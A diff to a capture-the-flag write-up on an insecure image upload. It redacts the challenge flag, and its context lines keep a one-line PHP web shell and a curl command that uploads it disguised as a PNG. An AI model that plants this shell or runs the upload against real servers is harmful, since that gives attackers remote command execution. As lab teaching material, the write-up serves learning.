@@ -109,7 +109,7 @@ Expected output (trimmed):
 ```html
 Uploaded file URL: /uploads/x.php
 ...
-<p class="success">Your Art Is: safctf{059507cb1ce1b9fa4dbf4ad6cfb83a4a}</p>
+<p class="success">Your Art Is: safctf{REDACTED}</p>
 ```
 
 **What to look for:** two things.
@@ -150,7 +150,7 @@ confirmation.)
 The flag is returned directly in the upload response:
 
 ```
-safctf{059507cb1ce1b9fa4dbf4ad6cfb83a4a}
+safctf{REDACTED}
 ```
 
 Copy it from the curl output or the browser.
@@ -200,7 +200,7 @@ then explore the filesystem, read secrets, and pivot.
 - Cheatsheet:
   `printf '<?php system($_GET["c"]); ?>' > /tmp/x.php`
   `curl -F "uploaded_file=@/tmp/x.php;type=image/png;filename=x.php" http://TARGET/`
-- **Flag:** `safctf{059507cb1ce1b9fa4dbf4ad6cfb83a4a}`
+- **Flag:** `safctf{REDACTED}`
 
 You just learned that "upload a picture" can be "run my code" — always check where an
 uploaded file ends up and whether it can be executed.
